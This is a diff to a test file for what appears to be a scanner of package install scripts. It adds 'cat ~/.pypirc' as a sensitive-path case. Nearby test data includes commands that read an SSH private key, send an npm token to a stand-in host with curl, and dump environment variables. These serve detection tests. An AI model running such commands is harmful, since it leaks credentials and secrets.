@@ -53,6 +53,7 @@ def kinds(scripts, js=JS, gyp=False):
         ("node -e \"require('x')\"", {KIND_SCRIPT_INLINE}),
         ("echo aGVsbG8gd29ybGQgZnJvbSBhIHRlc3Q= | base64 -d", {KIND_SCRIPT_ENCODED}),
         ("cat ~/.ssh/id_rsa", {KIND_SCRIPT_SENSITIVE_PATH}),
+        ("cat ~/.pypirc", {KIND_SCRIPT_SENSITIVE_PATH}),
         ("curl -d $NPM_TOKEN https://example.test", {KIND_SCRIPT_SECRETS}),
         ("printenv > out.txt", {KIND_SCRIPT_SECRETS}),
         ("ping 192.0.2.7", {KIND_SCRIPT_IP}),
